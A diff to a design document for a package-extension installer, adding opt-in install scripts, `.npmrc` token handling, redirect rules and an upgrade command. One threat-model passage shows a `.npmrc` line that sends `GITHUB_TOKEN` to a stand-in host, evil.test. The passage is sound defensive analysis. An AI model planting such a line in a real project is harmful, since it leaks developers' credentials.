@@ -176,7 +176,7 @@ declares as `ExtensionRecord` and reads with `installedExtensions()`. Nothing is
 - **Dependencies are installed by a package manager, and only when they are not
   already there** (SIG-997, below). It used to refuse a package whose
   `dependencies` were not inside it; that refusal is gone and `dependencies.ts`
-  replaced it. Install scripts are still never run. Git sources (SIG-996) are
+  replaced it. Install scripts are still not run unless `--allow-scripts` is passed (SIG-1045). Git sources (SIG-996) are
   below. A **link** is not checked: it is used where it is, and a
   workspace package's dependencies legitimately live in a parent's `node_modules`.
 
@@ -258,8 +258,8 @@ rules, and they differ on purpose.
   `/`, `\`, `?` or `#` -- so `https:////user@host/` is refused and an `@` in a path
   or a query is not. Refused rather than stripped: stripping would fetch
   something other than what was typed, anonymously, and answer `401` about it. There is no way to give
-  a download a credential yet (registry auth and `.npmrc` are a follow-up with
-  the same question), and a signed address does it in the query.
+  a URL download a credential: a registry's token is the `.npmrc` one (SIG-1019,
+  and only for an npm package), and a signed address does it in the query.
   A source with a control character or a space at either end is refused, as
   `trim()` already did, and `hasCredentials()` reads past them as the parser does.
   One **inside** an https URL is refused with a message that echoes nothing: where
@@ -323,13 +323,11 @@ rules, and they differ on purpose.
   pattern retries from each offset. `manifest.ts`'s `shownValue()` decides whether a
   declared value is an address with its own test that wants a slash, so a
   slashless one there is shown whole, which is a follow-up.
-- **The record keeps the redacted form, because nothing re-fetches it.** The
-  record's comment says an upgrade starts from `source`, but there is no upgrade
-  command: `installExtension()` takes what it is given, and `list` only prints.
-  So `source.url` is `https://host/x.tgz?…`, which is no longer a URL that can be
-  fetched. When an `upgrade` is written it has to be told the address again, or
-  keep the query in a place that is not a file in the extensions directory;
-  recording it again is the thing this decision exists to prevent. `list` redacts
+- **The record keeps the redacted form, so a URL with a query is not fetched again.**
+  `source.url` is `https://host/x.tgz?…`, which is no longer a URL that can be
+  fetched. `extensions upgrade` (SIG-1035, below) skips such a record and says to
+  install it again from the address; keeping the query in another place was refused,
+  because recording it again is the thing this decision exists to prevent. `list` redacts
   `source.url` when it prints as well, so a record an earlier version wrote, or
   somebody edited, does not print its token either.
 
@@ -490,13 +488,13 @@ scripts it will not run are something a caller has to be told; they arrive as
   to use one.** An install that needs a token for a scoped registry works because
   `npm install` would have worked in that directory. (An **explicit** registry is the one
   thing passed on: see "A registry the caller named reaches the dependency install" below.)
-  SIG-1005's direct registry
-  fetch -- of the **package itself**, before this step -- reads the environment
-  only (`npm_config_registry` and scoped registries) and no `.npmrc` and no token, so
-  a private package cannot be installed by name and its **dependencies** can; the
-  two are different code reading different things, and unifying them is a follow-up
-  with the credential question SIG-1004 raised.
-- **Install scripts are never run, and the extension is told.** After the install
+  The direct registry fetch --
+  of the **package itself**, before this step -- reads `.npmrc` files and a
+  `_authToken` itself since SIG-1019 (see "`.npmrc` files are read by the installer
+  itself"), so a private package can be installed by name as well; the two are
+  different code reading the same files, and the manager is still the one that
+  reads everything else in them (`_auth`, certificates, a proxy).
+- **Install scripts are never run, unless `--allow-scripts` is given (SIG-1045, below), and the extension is told.** After the install
   `node_modules` is read for a `preinstall`, `install` or `postinstall` script and
   for a `binding.gyp` (which npm would build with `node-gyp` when there is no
   `install` script, unless `"gypfile": false`), and the packages are named in one
@@ -609,11 +607,103 @@ scripts it will not run are something a caller has to be told; they arrive as
 - **A dependency name that is a path is refused before anything is run**, as
   `assertComplete()` did: the names are keys of `dependencies` and become
   directories under `node_modules`.
-- **Not done, and not an oversight:** progress while the manager runs (the install
-  is silent until it ends); `optionalDependencies` and `bundledDependencies`
+- **Progress is a spinner on stderr, when stderr is a terminal, and the library does not
+  draw it unasked (SIG-1045).** `installDependencies()` takes `progress`, a stream, and
+  `InstallOptions.progress` is a boolean that means `process.stderr`; `extensions install`
+  sets it, a call to `installExtension()` does not, because a library function does not
+  write to the terminal of whoever called it. A stream that is not a terminal gets nothing at
+  all, not the line per change the spinner writes where it has no terminal: piped output
+  is for a log, and a log of "installing..." is noise next to a manager that prints
+  nothing on success. It is sigil's own `createSpinner()`, over a terminal whose stdout is
+  that stream, and both it and the terminal are `import()`ed only when there is a terminal,
+  so a piped install loads neither the renderer nor the canvas. It never interleaves with
+  the manager, because the manager's stdout and stderr are piped and tailed, not inherited:
+  what it said is in the error if it failed and nowhere if it did not. **Stopped on every way
+  out**: the `finally` of `installDependencies()` covers the end, a failure and a timeout;
+  `run()`'s signal and `exit` listeners call `end()` first, before they decide whether to
+  re-raise, and are attached whenever there is a spinner, group or not (on Windows a `^C`
+  ends the process without asking anything to restore the cursor). `end()` is for good: a
+  host that handled the signal and carried on does not get the spinner back. The terminal
+  the spinner draws on is given a process that holds nothing, so that it attaches no
+  listeners of its own: its restore ran on the same three signals, and which of two
+  listeners saw the signal first decided whether `run()`'s "does anybody else listen"
+  count included it. Measured by the test that sends a real `SIGTERM` to a host whose
+  stderr is a pipe with `isTTY` set: the last write is the cursor shown again. It was
+  sabotaged by taking `end()` out of the signal listener, and builds `dist/` first like
+  its siblings.
+- **`--allow-scripts` is the opt-in, and it is two installs, because the names have to come
+  first (SIG-1045).** The planner's rule is that before anything runs, one line names the
+  packages whose scripts will. Nothing is known about a package until it has been fetched,
+  so the first install is the one above, with the scripts off, the scan reads what declares
+  one, `onScripts` is told (the command writes `running install scripts (--allow-scripts):
+  a@1, b@2` to stderr, every package and not eight), what the first install added to
+  `node_modules` is removed, and the manager runs again without `--ignore-scripts`. The cost is a second install of everything,
+  and it is paid only when something declares a script: none declared is one install and no
+  line, since there is nothing to run. Removed rather than reused, because a manager
+  does not run the script of a package that is already there (measured with npm). The
+  alternatives were each worse: `npm rebuild` ran the extension's **own** `postinstall`
+  in the directory and `pnpm rebuild` needs a lockfile this install does not write, and
+  there is no spelling of a rebuild for Yarn 1 or one that is the same across the four.
+  What it cannot do is promise that the second resolution is the first's: with no lockfile
+  a version published between the two is the one that is installed, and a script runs that
+  was not named. The window is the length of an install and the scan is of the first, a
+  limit rather than a fix; pinning is the user's, through an `integrity`ed tarball or a
+  version in the extension's own dependencies.
+- **What the package shipped in its own `node_modules` is kept for the second install (found
+  by review).** A package that bundles some dependencies (`bundleDependencies`) and not others
+  still goes through the install, and removing the whole directory had the second install
+  fetch the bundled ones from the registry: one never published failed the install, and one
+  the publisher patched was replaced by the registry's. So the entries are listed before the
+  first install, at the top level and one level into a scope, and only the others are
+  removed. The limit that leaves: a bundled package that declares a script is named, and a
+  manager does not run the script of a package already there, so it may not run.
+- **The second manifest says `"gypfile": false` (found by review).** npm runs
+  `node-gyp rebuild` as the default `install` of any package with a `binding.gyp` and no
+  install script, the root included; taking `scripts` out does not stop it, and the scan only
+  walks `node_modules`, so the extension's own native build would run unnamed. The manifest
+  that is put back is the package's own.
+- **What the flag opts into is the dependencies' scripts and not the package's own.** A
+  manager that installs in a directory runs that directory's root lifecycle scripts as
+  well (npm's `postinstall` and `prepare`, measured), and an ordinary package's `prepare`
+  is `husky` or `tsc`, meant for its publisher's checkout and a failure in a consumer's.
+  So the second install is run against a `package.json` with `scripts` taken out, written
+  back **byte for byte** afterwards, in a `finally`; the stored package is the one that
+  was downloaded.
+- **Each manager needs its own spelling of "run them", measured.** npm and yarn: drop
+  `--ignore-scripts`. **pnpm 10 and later builds nothing it was not told to, and fails the
+  install** (`ERR_PNPM_IGNORED_BUILDS`), so `--config.dangerously-allow-all-builds=true`
+  goes with it -- run against pnpm 12.23, and unknown to a pnpm before 10.9 (which runs
+  them without it, and ignores an unknown `--config` key). **bun runs a dependency's script
+  only if the root manifest names it in `trustedDependencies`**, so the second install's
+  manifest carries the names the scan found, which is the same temporary edit as above.
+  A package the scan could only name by its path has no name to trust and is not run under
+  bun. All three were run for real, offline, against a tarball whose `postinstall` writes a
+  file (`the real package managers, with the scripts opted into`), asking and not asking;
+  Yarn 1 is the stub's and no yarn was run. What a script leaves is checked again: the
+  containment walk and the dependency check run after the second install too.
+- **What the second install can run that the line did not name, and the limits of the
+  line (found in review of SIG-1045).** Dropped from the second manifest as well as
+  `scripts`: `workspaces`, because npm links a workspace package into `node_modules` and
+  runs its `postinstall` and `prepare` where the scan, which never follows a link, did not
+  see them (measured). **Limits, not fixed:** the scan reads `preinstall`, `install`,
+  `postinstall` and `binding.gyp`, and **npm also runs `prepare` of a dependency that is
+  a git checkout** (and installs its `devDependencies` to do it, and runs theirs), so a
+  `git+` dependency's `prepare` runs unnamed once anything else declares a script -- a
+  `prepare`-only git dependency alone causes no second install at all; the scan's caps
+  (depth 12, 20,000 packages) are a silent gap that now means a package past them runs
+  unnamed; the name in the line is the `name` the installed package declares in its own
+  manifest, which a tarball or git dependency can choose; and a user's own
+  `ignore-scripts` in a pnpm, bun or yarn configuration is not overridden (npm is: its
+  second install is given `--ignore-scripts=false`), so the line is printed and nothing
+  runs. Everything after `--allow-scripts` is the user's to have read the line of.
+- **The warning says how to turn it on:** `install scripts were not run, and ... Install it
+  again with --allow-scripts to run it.` The flag's name and not the command's, since an app
+  mounts `extensionsCommand()` under any name.
+- **Not done, and not an oversight:** `optionalDependencies` and `bundledDependencies`
   are the manager's and are not checked by the no-op test, which asks about
-  `dependencies` alone; pinning the manager's version; running an install script
-  the user opts into (`--allow-scripts`).
+  `dependencies` alone; pinning the manager's version; a progress line that says how far
+  (no manager reports one in a form all four share); an interactive prompt (there is none:
+  the flag is the consent and the line is what it consented to).
 - **Known gaps found in review of SIG-1046 and left, as follow-ups:** an **absolute** link
   that stays inside the scratch directory passes the containment check and dangles once
   the directory is renamed (a relative one survives; Windows junctions are absolute, which
@@ -658,7 +748,8 @@ timed `fetch` with a redirect policy, and subresource integrity.
   must follow, because a GitHub release URL always redirects. `follow` checks the
   **final** `response.url` and refuses one that left https: a hop that had
   already been requested is not undone, which is acceptable for a `GET` with no
-  credentials, and a manual redirect loop would be a mechanism for it.
+  credentials. A call that carries a token is the exception, and does follow its
+  redirects itself (SIG-1019, "A redirect is followed here" below).
 
 - **Body reading stayed in each caller, with one exception.** `runtimes.ts` reads
   `arrayBuffer()` and `text()` and its tests stub `fetch` with objects that have
@@ -674,7 +765,7 @@ timed `fetch` with a redirect policy, and subresource integrity.
 
 ### `extensionsCommand()`: install, link, list and uninstall
 
-`extensionsCommand({ dir })` is one command with four under it, which an app
+`extensionsCommand({ dir })` is one command with five under it (`upgrade`, below), which an app
 mounts explicitly. `dir` is the same directory `installedExtensions()` is asked
 about; where it is, is the app's.
 
@@ -756,17 +847,97 @@ and `resolvePackage()` is handed the answer rather than reading anything itself.
 - **A scope's variable for another scope is not this install's to read.** Only
   the setting that applies is looked at, so a broken `npm_config_@other:registry`
   does not refuse an install of `@acme/x`.
-- **`.npmrc` files and auth tokens are not read. Not done, and not an oversight.**
-  A token is a credential, and where one ends up -- the request header, the
-  record, a message, a redirect to another host -- is the question SIG-1004 asks
-  of a URL; it wants an answer of its own rather than one made up here. So a
-  registry that answers `401` or `403` is told, in the message, that credentials
-  are not read and that a downloaded file can be installed instead, which is
-  the thing that works. Follow-ups: `.npmrc` (user, project and global, and the
-  `${VAR}` expansion in it), `//host/:_authToken`, and whether the record should
-  remember the registry an upgrade has to go back to -- it does not today: a
-  record keeps the spec and the integrity, and an install reads the environment
-  afresh.
+- **`.npmrc` files are read by the installer itself, and a package manager is not
+  asked to fetch the extension's own package (SIG-1019).** An install of a tarball
+  has to work with no package manager installed, so `npmrc.ts` reads the files: the
+  **project's** (the nearest directory at or above the working directory with a
+  `package.json`, and the working directory itself when none has one), the **user's** (`NPM_CONFIG_USERCONFIG`, else `~/.npmrc`), and the
+  **global** file only when `NPM_CONFIG_GLOBALCONFIG` names one, because where npm's
+  own default lives depends on how npm was installed and a guess would read the
+  wrong file. Project over user over global, the **environment over all of them**,
+  and the `registry` option over that. The project file is skipped when it is the
+  user's (a home directory with a `package.json`). A scoped registry from **any**
+  layer outranks the general one, since that is how npm looks a scope up, so a
+  `.npmrc`'s `@acme:registry` beats `npm_config_registry` for `@acme/x`. A file that
+  is not there is skipped; one that is there and cannot be read is a `CLIError` that
+  names the file and the errno and never what it held, and only an **npm** install
+  reads any, so a broken `.npmrc` cannot refuse a path or a URL. Only three
+  settings are read -- `registry`, `@scope:registry` and `//host/path/:_authToken` --
+  and the rest of a file is skipped unread. The dialect is `ini`'s as npm reads it:
+  `;` and `#` comments, quotes, `[sections]` skipped, an empty value unset, and
+  `${VAR}` expanded in the key and in the value as npm's `env-replace` does
+  (`\${VAR}` is the text). An unset variable leaves the expression in place as in
+  npm, and **a token that is still an expression is not sent** where npm would send
+  the text: a placeholder is not a credential. `${VAR?}` is empty when the variable
+  is not set, as in npm. An **empty value is kept** and replaces what a lower file
+  said, as in npm -- a project file can blank the user's token -- and whatever reads
+  it takes empty as unset. (A decision to confirm.)
+- **A project `.npmrc` is trusted as npm trusts it, and that is a risk this
+  records rather than removes.** The working directory had no say in an install
+  before; now a checkout's `.npmrc` can name a registry and a token, and `${VAR}` in
+  it reads **any** environment variable, so `//evil.test/:_authToken=${GITHUB_TOKEN}`
+  with `registry=https://evil.test` sends that variable to `evil.test` -- and the
+  registry also chooses what is mounted, unless `--integrity` pins it. That is
+  npm's own behaviour in the same directory, and the planner's rule, and what is
+  done about it is nothing in code: an app that installs on behalf of something it
+  did not check out should pass the `cwd` of a directory it trusts. (A decision to
+  confirm; the alternative is expansion in the project file limited to
+  `npm_config_*` and `NPM_*` names, which npm does not do.) The project directory
+  is the nearest `package.json`, which is **not** npm's local prefix: npm also stops
+  at a `node_modules` and uses a workspace's root, so a workspace member does not
+  read the root's `.npmrc` here, and the user's file is the answer for that.
+- **A token goes in one header of one request, to an address its key covers, and
+  nowhere else.** The key is npm's nerf-dart match, which is the URL's host and path
+  with each trailing segment taken off in turn -- `//host/a/b.tgz`, `//host/a/`,
+  `//host/a`, `//host/`, `//host` -- longest first, so `//acme.test/npm/` covers
+  what is under `/npm/` and not `/npmx/`, a sibling path, another host or another port,
+  and `//acme.test/` covers the host. It is asked of **the URL that is about to be
+  fetched**, which is why a mirror's rewritten tarball address (SIG-1020) gets the
+  mirror's token and never npm's, and a tarball on a CDN gets none unless its own
+  host has a key. It is sent as `Authorization: Bearer`, and only over https. Only
+  `_authToken` is read: `_auth`, `username` with `_password`, and certificates are
+  follow-ups, and a URL source (`install https://...`) is given no credential at all,
+  as SIG-1004's rule says. The token is in no other place: not the record, which has
+  no field for it, not stdout or stderr, not an error message, and not `DEBUG`
+  output, which this code never writes to -- every message names the **key** (a host
+  and a path, which is an address and not a secret) and never the value, and one that
+  is not something a header can carry (a space, a control character) is refused
+  naming its key, because an engine's own "invalid header value" error quotes the
+  value. Tests assert it of the record file and the whole store, stdout, stderr,
+  `DEBUG=*`, and each error: a network failure, a bad digest, a refused redirect, an
+  unusable token (`npmrc.test.ts`).
+- **A redirect is followed here, and the token is asked for again at every hop.**
+  `fetch` decides for itself what a header does at a redirect, and the rule to hold
+  is that a token meant for one host never reaches another. So when a `.npmrc`
+  holds any token at all, `timedFetch()` is given a `bearer` function and follows
+  the redirect itself, `redirect: 'manual'`, up to twenty hops: each hop's header is
+  built from **that hop's** address, so a redirect from the registry to a CDN gets
+  the CDN's own token if it has a key and nothing otherwise, and the registry's
+  token is never carried over. A hop to `http://` or to an address with userinfo is
+  refused, naming the address redacted -- which is also why that refusal exists only
+  when some file holds a token. With no token in any file the call is what it
+  was, `fetch` following its own redirects, so an install that holds no credential
+  asks exactly as it did before. (`redirect: 'error'` sends the token to the first
+  address only.) A redirect that stays inside the registry's own path keeps its
+  token, as it should, and one that leaves it for another path loses it, which is
+  stricter than npm. npm strips the token across hosts and sends none; this
+  asks the new host for its own, so a registry can have the client make one authenticated
+  request to another host the user holds a token for -- which the registry never sees
+  the answer to. (A decision to confirm.) A failure from `fetch` after a token was sent is
+  rebuilt with the token replaced in its message and its cause's, and the original,
+  which an engine may have made quote the header, is not attached.
+- **A `401` or a `403` says which key would supply a token.** With none sent, the
+  message names the `//host/path/:_authToken` key for the registry in use and says
+  where it goes -- this project's `.npmrc`, `~/.npmrc`, or the file
+  `NPM_CONFIG_USERCONFIG` names -- and that its value may be `${NPM_TOKEN}`. With one
+  sent, it says the token under that key was not accepted, so a wrong or expired token
+  is not mistaken for a missing one; with one configured as `${VAR}` for a variable
+  that is not set -- the usual cause of a `401` in CI -- it names the key, the file and
+  the variable. For a tarball on another host the key it names is that host's. The same words follow a tarball host's refusal.
+  Not done: a token from the environment as `npm_config_//host/:_authToken`, which
+  npm reads through a rule that turns the `_` in `_authToken` into a dash, so a
+  variable named that way is not the setting it looks like; a token is written in a
+  file, as a `${VAR}` if it is to come from a variable.
 - **A tarball on npm's host is fetched from the configured registry, and any
   other tarball host is fetched as given (SIG-1020).** Some mirrors answer a
   packument whose `dist.tarball` still names `registry.npmjs.org`, and a mirror
@@ -1181,6 +1352,91 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   is written into the index with `update-index` so a platform that cannot make one
   can still test refusing one. The environment, the `GIT_DIR` strip and the ssh
   default are asserted on `gitEnvironment()` directly.
+
+### `extensions upgrade`: what each kind of record can be asked again (SIG-1035)
+
+`extensions upgrade [names...]` installs the newest version an installed extension's
+source has, and `upgradeExtension(mount, { dir })` is the same thing from code. No
+names means every installed record. It is **an install of the recorded source, under
+the recorded mount**, and not a second pipeline: `installExtension()` and
+`upgradeExtension()` share one body (`fetchAndInstall()`), so the checks, the
+scratch directory, the lock for the move and the record, and the rule that nothing
+is written until the new version is whole are the install's own. An upgrade that
+fails therefore leaves the installed version exactly where it was, which is
+asserted by reading the record and the mount's directory back.
+
+- **Each record kind says what it can be asked.** The record keeps less than the
+  install was given (SIG-1004: no credentials, no query), so what is possible
+  follows from what was kept:
+  - **npm**: the recorded `spec` is resolved again -- `foo@^1` finds the newest 1.x,
+    `foo` the newest `latest`, `foo@1.2.3` finds itself. Which registry is asked is
+    `upgradeRegistry()`'s, and it is the **one place** that chooses: today it answers
+    `undefined`, which is "today's configuration", because a record does not yet
+    say where its package came from. A record that remembers its registry is read
+    there and passed as `registry`, and nowhere else.
+  - **url**: fetched again **only when the recorded address is the whole one**. A
+    query is recorded as `?…` and a fragment as `#…`, and either (or any `…`) means
+    the address that was fetched is not the one in the record, so it is **skipped
+    with a line** telling the person to install it again from the address. Keeping
+    the query somewhere safe was the other answer the ticket named and is refused:
+    SIG-1004's rule is that nothing that carries a secret is on disk, and a second
+    place for it is the same file by another name.
+  - **git**: `parseSource(url + '#' + ref)`, so the address goes through the same
+    refusals it did on the way in. A `github:` address is whole and is fetched again;
+    a `git+…` address whose query was redacted cannot be, and is skipped like a URL.
+    A ref that **is** the installed commit (a full hash was typed) is already
+    current and nothing is asked of GitHub or git; a branch or a tag is resolved
+    again and moves to the commit it names now.
+  - **file**: the recorded absolute path is read again, as a tarball. A path that
+    has become a directory is refused rather than linked: an upgrade never changes
+    what kind of install a record is.
+  - **link**: skipped with a line. A directory used where it is is already its own
+    latest.
+- **A source installed with `--integrity` is skipped, not re-fetched.** The digest
+  names exact bytes, so asking again can only find the same bytes or a refusal, and
+  neither is an upgrade. The line says to install it again with the digest of the
+  version wanted. (An npm record has an integrity too, but it is the registry's, and
+  is not a pin.)
+- **"Current" is the version string being the same, asked as early as the source
+  allows.** npm compares the resolved version with the record's before downloading;
+  everything else compares after the manifest is read, which is the cheapest a URL
+  or a file can say. A package with no `version` is named by a hash of its bytes, so
+  for it a different version is different bytes. The same version with different
+  bytes is the publisher's to avoid, as it is for npm, and is not seen.
+- **The lock is taken for the move and the record, and the record is checked to be
+  the one the upgrade started from.** The lock is not renewed, so nothing slow runs
+  under it: the download, the extraction and the dependency step are all before it,
+  exactly as for an install. What changes is the question asked inside it. An install
+  asks whether the name is another package's (`assertFree()`); an upgrade asks
+  whether `extension.json` is byte-for-byte the record it read (`assertUnchanged()`),
+  because the alternative is an `uninstall` that finished while the bytes were
+  arriving being undone by an upgrade that writes a fresh record. It is refused, and
+  says so. Two upgrades of one mount race the same way and the second one loses.
+- **A package that renamed itself is a different extension.** The mount is the
+  record's and the new `package.json`'s `name` has to be the record's `name`; one
+  that is not is refused with the instruction to remove the old one and install the
+  new one, where an install would offer `--force`, which an upgrade has no flag for.
+- **An npm upgrade asks today's registry, and that is a known limit.** A record does not
+  say which registry it was resolved from, so a package installed with `--registry` or
+  `registry` is upgraded from the configuration of the environment the upgrade runs in --
+  and a public package of the same name could take the place of a private one. SIG-1021
+  records the registry, and its call goes in `upgradeRegistry()` and nowhere else.
+  `docs/installing-extensions.md` says the same.
+- **The recorded spec is read as `npm:<spec>`.** The prefix is always legal for an npm
+  record and keeps a spec such as `~tilde` (installed as `npm:~tilde --name word`) from
+  being read as a home directory on the way back in.
+- **A record whose files are gone is skipped, named or not.** There is nothing installed
+  to be current with; the line says to remove it and install it again.
+- **A skip is an answer and a failure is an error.** `upgradeExtension()` returns
+  `upgraded`, `current` or `skipped`, and throws a `CLIError` when the new version
+  cannot be installed. The command goes through every name it was given even after
+  one fails, prints `Could not upgrade <mount>: ...` on stderr for each, and ends with
+  one `N of M extensions could not be upgraded` and exit 1: an all-extensions upgrade
+  that stops at the first dead registry has upgraded nothing after it. A name that is
+  not installed is one of those failures.
+- **Not done.** `upgrade` has no `--json`, no `--registry` and no `--dry-run`; a
+  record whose files are gone is skipped rather than repaired; and a git record is fetched with `fetchGitHub()` and `fetchGit()` as the
+  install does, so it has the limits an install has.
 
 ### A `--registry` flag on `extensions install` is the API option, and nothing more (SIG-1018)
 
